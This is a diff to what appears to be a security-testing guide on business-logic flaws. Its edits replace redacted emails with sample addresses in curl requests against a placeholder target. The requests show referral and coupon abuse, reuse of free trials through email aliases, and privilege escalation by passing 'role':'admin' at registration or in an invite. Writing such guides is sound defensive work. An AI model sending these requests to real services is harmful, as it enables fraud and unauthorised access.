@@ -199,7 +199,7 @@ Find ways to exploit promotional features and reward mechanisms.
 curl -s -X POST \
   -H "Authorization: Bearer $TOKEN" \
   -H "Content-Type: application/json" \
-  -d '{"referral_email": "<EMAIL-REDACTED>"}' \
+  -d '{"referral_email": "myown@email.com"}' \
   "https://target.example.com/api/referrals/invite"
 
 # Referral code reuse across multiple accounts
@@ -213,7 +213,7 @@ curl -s -X POST \
   "https://target.example.com/api/cart/apply-coupons"
 
 # Abuse free trial: re-register with same details
-# Test if <EMAIL-REDACTED> or <EMAIL-REDACTED> bypass duplicate detection
+# Test if email+1@domain.com or email@domain.com bypass duplicate detection
 
 # Gift card / credit manipulation
 # Buy gift card with gift card balance (circular)
@@ -235,7 +235,7 @@ Assess authorization logic for privilege escalation through business processes.
 # Role escalation via registration parameter
 curl -s -X POST \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"Test1234!","role":"admin"}' \
+  -d '{"email":"test@test.com","password":"Test1234!","role":"admin"}' \
   "https://target.example.com/api/auth/register"
 
 # Organization tenant boundary testing
@@ -255,7 +255,7 @@ curl -s -X POST \
 curl -s -X POST \
   -H "Authorization: Bearer $REGULAR_TOKEN" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","role":"admin"}' \
+  -d '{"email":"new@test.com","role":"admin"}' \
   "https://target.example.com/api/users/invite"
 ```
 
